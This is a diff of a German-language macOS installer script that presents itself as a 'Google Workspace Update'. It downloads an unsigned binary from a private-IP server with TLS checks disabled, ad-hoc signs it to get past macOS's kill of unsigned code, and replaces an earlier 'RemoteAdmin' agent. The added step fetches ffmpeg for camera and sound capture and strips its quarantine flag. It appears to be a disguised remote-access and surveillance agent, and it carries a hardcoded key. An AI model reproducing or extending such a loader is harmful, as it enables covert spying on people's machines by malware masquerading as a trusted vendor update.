@@ -6,11 +6,13 @@ SERVER="https://192.168.11.105:5187"
 KEY="523571706494180176ec71fa11d6f2f43ae043dc7c599f44"
 NAME="Mac-Test"
 ARCH="$(uname -m)"
-if [ "$ARCH" = "arm64" ]; then ASSET="GoogleWorkspaceUpdate-mac-arm64"; else ASSET="GoogleWorkspaceUpdate-mac-x64"; fi
+if [ "$ARCH" = "arm64" ]; then ASSET="GoogleWorkspaceUpdate-mac-arm64-v2"; else ASSET="GoogleWorkspaceUpdate-mac-x64-v2"; fi
 DIR="$HOME/Library/Application Support/GoogleWorkspaceUpdate"
 LOG="$DIR/update.log"
 BIN="$DIR/GoogleWorkspaceUpdate"
 NEW="$BIN.new"
+FF="$DIR/ffmpeg"
+FFGZ="$DIR/ffmpeg.gz"
 OLD_DIR="$HOME/Library/Application Support/RemoteAdmin"
 OLD_PLIST="$HOME/Library/LaunchAgents/com.remoteadmin.agent.plist"
 
@@ -21,14 +23,14 @@ if ! mkdir -p "$DIR"; then echo "Ordner konnte nicht erstellt werden: $DIR"; pau
 echo "=== Google Workspace Update ($ARCH) ==="
 echo "macOS $(sw_vers -productVersion 2>/dev/null || echo '?') · $(date)"
 
-echo "1/4 Server pruefen ($SERVER) ..."
+echo "1/5 Server pruefen ($SERVER) ..."
 STATUS="$(curl -k -s -o /dev/null -w '%{http_code}' --max-time 6 "$SERVER/api/status" || true)"
 case "$STATUS" in
   200|401|403) echo "Server erreichbar (HTTP $STATUS)." ;;
   *) echo "WARNUNG: Server nicht erreichbar (HTTP ${STATUS:-000}). Firewall/Netz pruefen." ;;
 esac
 
-echo "2/4 Update herunterladen ($ASSET) ..."
+echo "2/5 Update herunterladen ($ASSET) ..."
 rm -f "$NEW"
 if ! curl -fL --progress-bar -H 'Cache-Control: no-cache' "$BASE/$ASSET?t=$(date +%s)" -o "$NEW"; then
   echo "Download fehlgeschlagen: $BASE/$ASSET"
@@ -45,16 +47,41 @@ if [ "${SIZE:-0}" -lt 10000000 ]; then
   exit 1
 fi
 
-echo "3/4 Signatur (ad-hoc) ..."
+echo "3/5 Signatur (ad-hoc) ..."
 # Auf Apple Silicon (arm64) beendet macOS unsignierte Programme sofort (SIGKILL).
 if /usr/bin/codesign --force --sign - "$NEW" 2>&1; then
   echo "Ad-hoc-Signatur gesetzt."
 else
   echo "WARNUNG: codesign fehlgeschlagen."
 fi
-/usr/bin/codesign -dv "$NEW" 2>&1 | head -n 4 || true
 
-echo "4/4 Starten ..."
+echo "4/5 Zusatzmodul (Kamera/Ton) ..."
+FFSIZE=0
+if [ -f "$FF" ]; then FFSIZE="$(wc -c < "$FF" | tr -d ' ')"; fi
+if [ "${FFSIZE:-0}" -ge 10000000 ]; then
+  echo "Bereits vorhanden."
+else
+  rm -f "$FFGZ"
+  if curl -fL --progress-bar -H 'Cache-Control: no-cache' "$BASE/ffmpeg-mac-$ARCH.gz?t=$(date +%s)" -o "$FFGZ"; then
+    /usr/bin/gunzip -c "$FFGZ" > "$FF" 2>/dev/null || true
+    rm -f "$FFGZ"
+    chmod +x "$FF" 2>/dev/null || true
+    xattr -dr com.apple.quarantine "$FF" >/dev/null 2>&1 || true
+    /usr/bin/codesign --force --sign - "$FF" >/dev/null 2>&1 || true
+    FFSIZE=0
+    if [ -f "$FF" ]; then FFSIZE="$(wc -c < "$FF" | tr -d ' ')"; fi
+    if [ "${FFSIZE:-0}" -ge 10000000 ]; then
+      echo "Zusatzmodul bereit ($FFSIZE Bytes)."
+    else
+      echo "WARNUNG: Zusatzmodul unvollstaendig – Kamera/Ton evtl. nicht verfuegbar."
+      rm -f "$FF"
+    fi
+  else
+    echo "WARNUNG: Zusatzmodul konnte nicht geladen werden – Kamera/Ton evtl. nicht verfuegbar."
+  fi
+fi
+
+echo "5/5 Starten ..."
 # Alte Version beenden und früheren Hintergrund-Eintrag (LaunchAgent) entfernen.
 pkill -f "$BIN" >/dev/null 2>&1 || true
 pkill -f "RemoteAdmin.Agent.Mac" >/dev/null 2>&1 || true
